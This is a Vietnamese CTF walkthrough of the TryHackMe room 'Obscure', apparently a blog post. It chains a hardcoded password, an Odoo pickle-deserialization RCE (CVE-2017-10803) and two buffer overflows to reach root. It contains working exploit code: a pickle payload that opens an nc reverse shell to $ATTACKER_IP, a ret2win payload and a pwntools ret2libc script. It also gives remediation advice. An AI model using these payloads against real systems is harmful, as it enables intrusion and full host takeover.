@@ -1,0 +1,228 @@
+---
+title: 'Obscure'
+description: 'Một binary khôi phục mật khẩu trên FTP anonymous giấu một credential hardcoded để đăng nhập Odoo 10, module Database Anonymization bị khai thác (CVE-2017-10803) cho một shell pickle-deserialization trong container; một binary SUID ret2win cho root trong container và, dùng lại với cùng dịch vụ trên Docker host, một shell user; và một binary sudo-NOPASSWD NX+ASLR gục trước một ret2libc để lên root.'
+date: 2026-04-04
+platform: tryhackme
+room: 'Obscure'
+roomUrl: 'https://tryhackme.com/room/obscured'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'cve'
+  - 'rce'
+  - 'reverse-engineering'
+  - 'docker'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'security through obscurity'
+  - 'hardcoded credentials'
+  - 'insecure deserialization'
+translation: done
+draft: false
+---
+
+## **Obscure — Một Bí Mật Hardcoded Trong Binary, Một Odoo Pickle RCE, Và Hai Buffer Overflow Lên Root**
+
+_Một walkthrough của phòng "Obscure" trên TryHackMe. FTP anonymous trao cho ta một binary "khôi phục mật khẩu" mà bí mật được nướng thẳng vào mã của chính nó; mật khẩu đó đăng nhập Odoo 10, và Odoo gục trước một RCE pickle-deserialization (CVE-2017-10803). Từ một shell trong container, một binary SUID_ _`ret2win`_ _— dùng lại với cùng dịch vụ trên Docker host — đưa ta lên host dưới quyền một user thật, và một binary sudo-NOPASSWD có NX và ASLR được kết liễu bằng một_ _`ret2libc`_ _để lên root._
+
+> Obscure là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Các flag, mật khẩu khôi phục, hash mật khẩu, và SSH private key đã được che. Các giá trị hiển thị dưới dạng `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+FTP anonymous phục vụ một binary `password` → reverse nó lộ ra một phản hồi **hardcoded**: đúng employee id sẽ in ra một mật khẩu admin của Odoo (security by obscurity) → mật khẩu đó + bản backup Odoo lộ ra đăng nhập `admin@antisoft.thm` vào **Odoo 10** → module Database Anonymization deserialize một **pickle** của kẻ tấn công (CVE-2017-10803) → shell với tư cách `odoo` **bên trong một container** (flag 1) → một binary **SUID** **`ret2win`** `/ret` thuộc root cho root trong container, và cùng dịch vụ đó đang lắng nghe trên **Docker host** tại `172.17.0.1:4444`, nên cùng một overflow cho một shell với tư cách `zeeshan` trên host (user flag) → lấy SSH key của `zeeshan` → `sudo -l` cho phép `(root) NOPASSWD: /exploit_me`, một binary NX+ASLR được đánh bại bằng một **`ret2libc`** → **root**.
+
+Cả box "obscure" một cách cố ý — một bí mật trong binary, một dịch vụ giấu cách một hop, và hai overflow mà không sự che giấu nào bảo vệ được.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Ba cổng — FTP (cho anonymous), SSH, và một app web Odoo trên Werkzeug/Python 2.7:
+
+```text
+21/tcp open  ftp     vsftpd 3.0.3   (Anonymous FTP login allowed)
+22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
+80/tcp open  http    Werkzeug httpd 0.9.6 (Python 2.7.9)
+```
+
+FTP anonymous lộ một thư mục `pub/` với một ghi chú gợi ý và một binary:
+
+```bash
+ftp -A $IP   # anonymous
+# pub/notice.txt  -> "...we've made a temporary password application" (antisoft.thm)
+# pub/password    -> ELF 64-bit executable
+```
+
+### **Lỗ hổng — app "khôi phục mật khẩu" mang sẵn mật khẩu**
+
+Binary `password` hỏi một "employee id" và từ chối các lần đoán. Decompile nó (Ghidra) cho thấy cả kiểm tra lẫn phần thưởng đều được nướng sẵn: nhập đúng id hardcoded và nó in ra một mật khẩu hardcoded.
+
+```text
+$ ./password
+Please enter your employee id that is in your email
+971234596
+remember this next time '<redacted>'
+```
+
+<Callout type="insight">
+
+Đây là cái tên của phòng được hiện thực hóa: **security through obscurity**. Một bí mật biên dịch vào một binary phía client không phải là bí mật — bất kỳ ai đọc được byte (và FTP đã phát chúng ra một cách anonymous) đều khôi phục được nó bằng một decompiler. Cùng mật khẩu đó sau đó mở khóa chặng tiếp theo, nên một chuỗi được reverse làm sụp "app khôi phục" thành một lần đăng nhập admin.
+
+</Callout>
+
+### **Bước 1 — từ FTP tới một lần đăng nhập admin Odoo**
+
+Mật khẩu khôi phục được mở khóa một bản backup database (cũng truy cập được qua app), và `dump.sql` từ nó điểm danh admin Odoo và lưu một hash `pbkdf2-sha512`:
+
+```bash
+grep antisoft.thm dump.sql
+# admin@antisoft.thm ... $pbkdf2-sha512$12000$...$<redacted>
+```
+
+Ta không cần crack nó — mật khẩu hardcoded _chính là_ mật khẩu admin. Đăng nhập Odoo:
+
+```text
+admin@antisoft.thm : <redacted>      # Odoo 10.0
+```
+
+### **Bước 2 — Odoo Database Anonymization pickle RCE (CVE-2017-10803)**
+
+Module Database Anonymization của Odoo 10 serialize database bằng Python `pickle` và de-serialize nó khi "reverse anonymization." `pickle.loads` trên dữ liệu kẻ tấn công là thực thi mã, nên một pickle được chế tác chạy một lệnh do ta chọn.
+
+<Callout type="insight">
+
+`pickle` không phải là một định dạng dữ liệu an toàn — một class có phương thức `__reduce__` sẽ chạy mã tùy ý khi được unpickle. CVE-2017-10803 đúng là điều này: bước "de-anonymize" chỉ dành cho admin nạp một pickle được upload, nên một admin đã xác thực (mà giờ ta chính là) có được thực thi mã với tư cách user dịch vụ Odoo.
+
+</Callout>
+
+Dựng pickle độc hại (một `__reduce__` gọi `os.system` với một reverse shell), cài và chạy **Database Anonymization**, rồi upload pickle và nhấn **Reverse the Database Anonymization**:
+
+```python
+import os, cPickle
+class Exploit(object):
+    def __reduce__(self):
+        return (os.system, (("rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4444 >/tmp/f"),))
+cPickle.dump(Exploit(), open("exploit.pickle","wb"), cPickle.HIGHEST_PROTOCOL)
+```
+
+Listener bắt được một shell với tư cách `odoo` — và `/.dockerenv` cùng hostname cho thấy ta đang **trong một container**. Flag đầu tiên ở đây:
+
+```text
+uid=105(odoo) ...  (hostname b8a9bbf1f380)
+$ cat /var/lib/odoo/flag.txt
+THM{<redacted>}
+```
+
+### **Bước 3 — một SUID** **`ret2win`\*\***, rồi cùng lỗi đó trên Docker host\*\*
+
+Liệt kê tìm ra một binary **SUID** thuộc root `/ret` đọc input bằng `gets()` — một stack overflow kinh điển. Nó còn chứa một hàm `win()` tại `0x400646`. Một pattern cyclic đặt offset tới địa chỉ trả về được lưu là **136** byte; ghi đè nó bằng `win()` (cộng một gadget `ret` trần tại `0x4004d1` để căn chỉnh stack 16 byte):
+
+```python
+# gen_payload.py
+from pwn import p64
+offset = 136
+payload = b"A"*offset + p64(0x4004d1) + p64(0x400646)   # align + win()
+open("payload.p","wb").write(payload)
+```
+
+Đưa nó vào (giữ stdin luôn mở) chạy `win()` với tư cách root — nhưng chỉ là root _bên trong container_, và `/root/root.txt` chỉ nói "you rooted a docker container." Mục tiêu thật sự cách một hop: `/etc/hosts` và một `nmap` tĩnh lộ ra Docker host tại `172.17.0.1` đang lắng nghe trên **4444**, phục vụ _cùng_ binary `ret`:
+
+```bash
+(cat /tmp/payload.p; cat) | nc 172.17.0.1 4444
+# uid=1000(zeeshan) gid=1000(zeeshan) groups=1000(zeeshan),27(sudo)
+```
+
+Điều đó đưa ta lên host `hydra` với tư cách `zeeshan`. User flag và một SSH private key nằm trong thư mục home:
+
+```text
+$ cat user.txt
+THM{<redacted>}
+$ cat .ssh/id_rsa        # saved locally (key redacted)
+```
+
+Dùng key để có một phiên SSH ổn định:
+
+```bash
+chmod 600 id_rsa
+ssh -i id_rsa zeeshan@$IP
+```
+
+### **Bước 4 — một** **`ret2libc`** **trên binary sudo-NOPASSWD để lên root**
+
+`zeeshan` được chạy một thứ với tư cách root mà không cần mật khẩu — lại một binary dính lỗi nữa:
+
+```text
+User zeeshan may run the following commands on hydra:
+    (root) NOPASSWD: /exploit_me
+```
+
+`/exploit_me` gọi `setuid(0)` rồi `gets()` (overflow tại offset **40**), nhưng với **NX bật và ASLR bật** thì không có `win()` và không có stack thực thi được. Câu trả lời là `ret2libc`: rò rỉ một địa chỉ libc lúc runtime, tính base, rồi trở về `system("/bin/sh")`.
+
+<Callout type="insight">
+
+NX chặn shellcode và ASLR ngẫu nhiên hóa libc, nên không thể hardcode `system`. ROP hai giai đoạn đánh bại cả hai: đầu tiên ROP `pop rdi; ret` → `puts@GOT` → `puts@PLT` → quay lại `main` để **rò rỉ địa chỉ thật** của `puts`; trừ offset libc của nó để ra **libc base**; rồi payload thứ hai trở về `system` với `/bin/sh` trong `rdi`. Vì binary chạy `setuid(0)` (qua sudo), shell thu được là root.
+
+</Callout>
+
+```python
+# ret2libc (pwntools, offset 40, libc 2.23)
+from pwn import *
+binary = context.binary = ELF("./exploit_me", checksec=False); rop = ROP(binary)
+p = ssh(host="$IP", user="zeeshan", keyfile="id_rsa").process("/exploit_me")
+pad = b"A"*40
+p.recvline()
+p.sendline(pad + p64(rop.find_gadget(["pop rdi","ret"])[0]) + p64(binary.got.puts) + p64(binary.plt.puts) + p64(binary.symbols.main))
+leak = u64(p.recvline().strip().ljust(8,b"\0"))
+libc = ELF("./libc-2.23.so", checksec=False); base = leak - libc.symbols["puts"]
+p.sendline(pad + p64(rop.find_gadget(["pop rdi","ret"])[0]) + p64(base+next(libc.search(b"/bin/sh"))) + p64(base+libc.symbols["system"]))
+p.interactive()
+```
+
+```text
+# id
+uid=0(root) gid=1000(zeeshan) groups=1000(zeeshan),27(sudo)
+# cat /root/root.txt
+THM{<redacted>}
+```
+
+FTP → bí mật được reverse → Odoo pickle RCE → container → `ret2win` → Docker host → `zeeshan` → `ret2libc` → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) cho Odoo RCE, với một chuỗi vươn tới root trên host:
+
+- **Security through obscurity / credential hardcoded** — một binary phía client trên FTP anonymous làm lộ mật khẩu admin cho bất kỳ ai reverse nó.
+- **Insecure deserialization (CVE-2017-10803)** — anonymization dựa trên pickle của Odoo thực thi mã tùy ý cho một admin đã xác thực.
+- **Memory corruption** — hai buffer overflow `gets()` không giới hạn (một SUID `ret2win` và một sudo-NOPASSWD `ret2libc`) leo lên root trong container và trên host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Giữ bí mật ra khỏi các binary phía client, và khóa chặt FTP.** Một mật khẩu biên dịch vào là khôi phục được; tắt FTP anonymous và đừng bao giờ đóng gói credential vào các file phân phối.
+2. **Vá Odoo và đừng bao giờ unpickle dữ liệu không tin cậy.** Nâng cấp qua khỏi CVE-2017-10803; dùng một định dạng an toàn, có kiểm tra schema thay vì `pickle` cho bất kỳ input nào kẻ tấn công chạm tới được.
+3. **Build lại các binary dính lỗi một cách an toàn.** Thay `gets()` bằng input có giới hạn, biên dịch với stack canary, full RELRO, và PIE, và đừng phơi chúng ra mạng hay qua `sudo` NOPASSWD.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Che giấu không phải là bảo vệ.** Một mật khẩu bên trong một binary, một dịch vụ bind vào một interface nội bộ — cả hai đều "obscure" và cả hai đều gục trước người chỉ đơn giản nhìn vào.
+- **`pickle`** **nghĩa là RCE.** Bất kỳ `pickle.loads` nào trên dữ liệu người dùng có thể tác động đều là thực thi mã từ xa; CVE chỉ là cái tên thương hiệu cho sai lầm đó.
+- **Cùng một lỗi di chuyển được.** Payload `ret2win` của container chạy y nguyên trên bản sao của host ở cổng 4444 — cùng binary, cùng offset.
+- **NX + ASLR chỉ nâng rào cản.** Một lần rò rỉ duy nhất qua `puts` biến "không có `win()`" thành một `ret2libc` trọn vẹn; mitigation làm chậm khai thác, chứ không thay thế việc sửa lỗi overflow.
+
+Cảm ơn bạn đã đọc. Obscure đúng với cái tên của nó — một chuỗi những thứ được giấu đi thay vì được bảo vệ — và mỗi lớp đều gục trước việc đọc những gì đã nằm đó ngay từ đầu.
